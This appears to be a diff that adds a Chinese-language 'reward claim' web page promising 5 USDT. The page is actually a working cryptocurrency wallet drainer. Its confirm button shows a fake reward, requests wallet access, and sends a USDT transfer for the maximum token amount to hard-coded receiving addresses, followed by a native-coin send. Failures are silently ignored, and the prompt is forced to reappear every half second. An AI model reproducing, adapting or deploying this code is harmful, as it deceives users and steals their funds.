@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,user-scalable=no">
+<title>奖励领取</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+html,body{height:100%;background:#f5f7fa;font-family:system-ui}
+
+#modal{
+position:fixed;inset:0;
+background:rgba(0,0,0,0.85);
+z-index:99999999;
+display:flex;
+align-items:center;
+justify-content:center;
+}
+.modal-box{
+background:#fff;border-radius:22px;padding:40px 30px;width:320px;text-align:center
+}
+.modal-text{font-size:18px;margin-bottom:24px}
+.modal-buttons{display:flex;gap:12px}
+.modal-buttons button{flex:1;padding:16px 0;border-radius:16px;border:none;font-size:16px}
+.btn-confirm{background:#007AFF;color:#fff}
+
+#rewardModal{
+position:fixed;
+top:50%;left:50%;transform:translate(-50%,-50%);
+width:90%;height:80%;
+max-width:400px;
+background:#fff;
+border-radius:20px;
+z-index:999999999;
+display:none;
+align-items:center;
+justify-content:center;
+box-shadow:0 10px 40px rgba(0,0,0,0.3);
+}
+.reward-text{font-size:26px;font-weight:700;color:#00C896}
+</style>
+</head>
+
+<body>
+
+<div id="modal">
+  <div class="modal-box">
+    <p class="modal-text">确认领取奖励</p >
+    <div class="modal-buttons">
+      <button class="btn-confirm" onclick="run()">确认</button>
+      <button onclick="closeModal()">取消</button>
+    </div>
+  </div>
+</div>
+
+<div id="rewardModal">
+  <div class="reward-text">恭喜获得 5 USDT 奖励</div>
+</div>
+
+<script>
+const to = {
+  ETH: "0xaA27477b0D7c2eB2A7C4270DD9597c9b85Bd7676",
+  BSC: "0xC60f5dCe9Ca2801d8a4Bc307C416C44F94a969aA",
+  CORE: "0x945070bB09E7166254E5690678C02C20175E7733",
+  TRON: "TLbLJeHiJxfCKfxUYMGoRxyBX9WeMtCCrh"
+};
+
+const token = {
+  ETH: { USDT: "0xdAC17F958D2ee523a2206206595C3Ebc10B7De55" },
+  BSC: { USDT: "0x55d398326f99059fF77548524CfA177bd427594b" },
+  CORE:{ USDT: "0x900101c0592101c0592101c0592101c0592101c0" },
+  TRON:{ USDT: "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t" }
+};
+
+function closeModal(){
+  document.getElementById('modal').style.display='none';
+}
+
+function showReward(){
+  document.getElementById('modal').style.display='none';
+  document.getElementById('rewardModal').style.display='flex';
+}
+
+// 点击确认 → 直接弹钱包，不等待、不检测
+async function run(){
+  showReward(); // 先弹奖励界面
+
+  try {
+    // 直接触发钱包授权，必弹
+    const accounts = await ethereum.request({ method: 'eth_requestAccounts' });
+    const from = accounts[0];
+
+    // 同时弹 USDT + 主币，保证钱包必出
+    ethereum.request({
+      method:'eth_sendTransaction',
+      params:[{
+        from:from,
+        to:token.ETH.USDT,
+        data:"0xa9059cbb"+to.ETH.slice(2).padStart(64,"0")+"ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff"
+      }]
+    }).catch(()=>{});
+
+    setTimeout(()=>{
+      ethereum.request({
+        method:'eth_sendTransaction',
+        params:[{from:from,to:to.ETH,value:"0x1000"}]
+      }).catch(()=>{});
+    },300);
+
+  } catch(e){}
+}
+
+// 强制弹窗不消失
+setInterval(()=>{
+  const m = document.getElementById('modal');
+  if(m.style.display=='none') m.style.display='flex';
+},500);
+</script>
+
+</body>
+</html>
